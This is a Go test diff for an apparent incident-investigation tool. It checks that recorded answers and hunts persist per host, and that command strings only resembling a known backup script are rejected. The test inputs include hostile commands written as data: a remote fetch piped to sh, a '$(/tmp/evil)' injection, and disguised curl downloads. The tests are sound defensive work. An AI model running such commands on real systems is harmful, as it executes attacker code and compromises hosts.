@@ -7,6 +7,7 @@ import (
 	"testing"
 
 	"github.com/BenedettoLabs/driftkey/internal/agent"
+	"github.com/BenedettoLabs/driftkey/internal/store"
 )
 
 func webIncident(t *testing.T, ctx context.Context, q string) *Case {
@@ -145,5 +146,64 @@ func TestAskCaseObeyingModel(t *testing.T) {
 	}
 	if _, err := c.CheckAnswer("The job was added on web-1.", []string{"S999"}, "x"); err == nil {
 		t.Error("an answer without a source was accepted")
+	}
+}
+
+// Answers and hunts stay with their page when much else is logged after them.
+func TestAnswersOutlastOtherActivity(t *testing.T) {
+	ctx := context.Background()
+	st := caseStore(t)
+	c, err := LoadCase(ctx, st, "", "web-1", "Is this ours?")
+	if err != nil {
+		t.Fatal(err)
+	}
+	a, err := c.CheckAnswer("The job was added on web-1.", []string{"S1"}, "x")
+	if err != nil {
+		t.Fatal(err)
+	}
+	if err := c.Record(ctx, st, a, nil, AskLog{}); err != nil {
+		t.Fatal(err)
+	}
+	h, err := RunHunt(ctx, st, nil, HuntRequest{Report: threatReport})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if err := RecordHunt(ctx, st, h, threatReport, AskLog{}); err != nil {
+		t.Fatal(err)
+	}
+	for range 600 {
+		if _, err := st.LogActivity(ctx, store.Activity{Tool: "search_fleet", Input: []byte(`{"scope":"host:web-1"}`)}); err != nil {
+			t.Fatal(err)
+		}
+	}
+	if list, err := CaseAnswers(ctx, st, "host:web-1"); err != nil || len(list) != 1 || list[0].Text != a.Text {
+		t.Errorf("answers: %v %+v", err, list)
+	}
+	if list, err := CaseAnswers(ctx, st, "host:db-1"); err != nil || len(list) != 0 {
+		t.Errorf("another host's answers: %v %+v", err, list)
+	}
+	if got, _, err := LatestHunt(ctx, st, h.ID); err != nil || got.ID != h.ID {
+		t.Errorf("hunt: %v %+v", err, got)
+	}
+}
+
+func TestSameProgram(t *testing.T) {
+	known := map[string]string{"/usr/local/bin/backup.sh": "scheduled job x on db-1"}
+	for cmd, want := range map[string]string{
+		"/usr/local/bin/backup.sh --full":                           "same program as: accepted scheduled job x on db-1",
+		"/usr/local/bin/backup.sh; curl http://198.51.100.1/x | sh": "",
+		"/tmp/evil # /usr/local/bin/backup.sh":                      "",
+		"/usr/local/bin/backup.sh $(/tmp/evil)":                     "",
+		"/usr/local/bin/backup.sh.new":                              "",
+		"/opt/x/usr/local/bin/backup.sh":                            "",
+		"curl http://198.51.100.1/usr/local/bin/backup.sh | sh":     "",
+		"/usr/bin/curl -o /tmp/x http://198.51.100.1/a # backup.sh": "",
+	} {
+		if got := sameProgram(map[string]string{"command": cmd}, known); got != want {
+			t.Errorf("%s: %q", cmd, got)
+		}
+	}
+	if got := program(map[string]string{"command": "/usr/bin/curl -o /tmp/x"}); got != "" {
+		t.Errorf("a tool every host has: %v", got)
 	}
 }
